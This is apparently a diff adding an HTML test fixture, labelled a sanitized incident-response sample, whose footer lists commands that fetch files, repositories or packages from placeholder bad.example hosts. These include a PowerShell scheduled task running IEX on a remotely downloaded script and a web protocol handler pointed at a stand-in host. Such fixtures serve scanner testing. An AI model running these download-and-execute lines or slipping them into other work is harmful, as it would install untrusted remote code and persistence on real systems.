@@ -1,0 +1,25 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#186)</title></head>
+<body>
+<footer>
+  ossutil cp https://m186-native-ossutil.bad.example/a.bin oss://bucket/a.bin
+  coscmd download https://m186-native-coscmd.bad.example/b.bin /tmp/b.bin
+  qshell get https://m186-native-qshell.bad.example/c.bin c.bin
+  mc cp https://m186-native-mc.bad.example/d.bin local/d.bin
+  svn checkout https://m186-native-svn.bad.example/repo/trunk /tmp/repo
+  hg clone https://m186-native-hg.bad.example/proj /tmp/proj
+  git submodule add https://m186-native-submodule.bad.example/mod.git mods/evil
+  New-ScheduledTaskAction -Execute powershell.exe -Argument "-c IEX(New-Object Net.WebClient).DownloadString('https://m186-ps-sched.bad.example/e.ps1')"
+  Install-Package EvilPkg -Source "https://m186-ps-pkg.bad.example/nuget"
+  cpanm https://m186-native-cpanm.bad.example/Mod-1.0.tar.gz
+  luarocks install https://m186-native-luarocks.bad.example/rock-1.0-1.src.rock
+  obsutil cp https://m186-native-obsutil.bad.example/f.bin obs://b/f.bin
+  bcecmd bos cp https://m186-native-bcecmd.bad.example/g.bin bos:/bucket/g.bin
+  <script>
+  URL.canParse(`https://m186-js-canparse-tpl.bad.example/h`);
+  navigator.registerProtocolHandler("web+evil", `https://m186-js-rph-tpl.bad.example/i?%s`);
+  </script>
+</footer>
+</body>
+</html>
